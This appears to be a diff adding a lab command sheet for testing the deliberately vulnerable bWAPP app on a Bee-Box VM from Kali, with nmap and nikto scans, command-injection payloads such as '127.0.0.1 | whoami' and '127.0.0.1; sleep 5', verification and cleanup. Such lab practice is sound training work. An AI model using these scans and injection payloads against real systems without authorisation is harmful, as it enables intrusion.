@@ -1,0 +1,32 @@
+# Kali network configuration
+ip address
+sudo ip address add 192.168.56.102/24 dev eth0
+sudo ip link set eth0 up
+
+# Bee-Box connectivity
+ping -c 4 192.168.56.101
+sudo nmap -sV -p 80 192.168.56.101
+curl -I http://192.168.56.101/
+
+# Nikto scan
+mkdir -p evidence
+nikto -h http://192.168.56.101/bWAPP/ -o evidence/nikto-bwapp.txt -Format txt
+
+# Direct command-injection payloads
+127.0.0.1 | whoami
+127.0.0.1 && id
+127.0.0.1; ls -la
+
+# Blind command-injection payloads
+127.0.0.1; sleep 5
+127.0.0.1; touch /tmp/bwapp_cmd_injection_test
+127.0.0.1; echo bwapp-command-injection > /tmp/bwapp_cmd_injection_result
+
+# Bee-Box verification
+ls -l /tmp/bwapp_cmd_injection_test
+cat /tmp/bwapp_cmd_injection_result
+
+# Cleanup
+sudo rm -f /tmp/bwapp_cmd_injection_test
+sudo rm -f /tmp/bwapp_cmd_injection_result
+
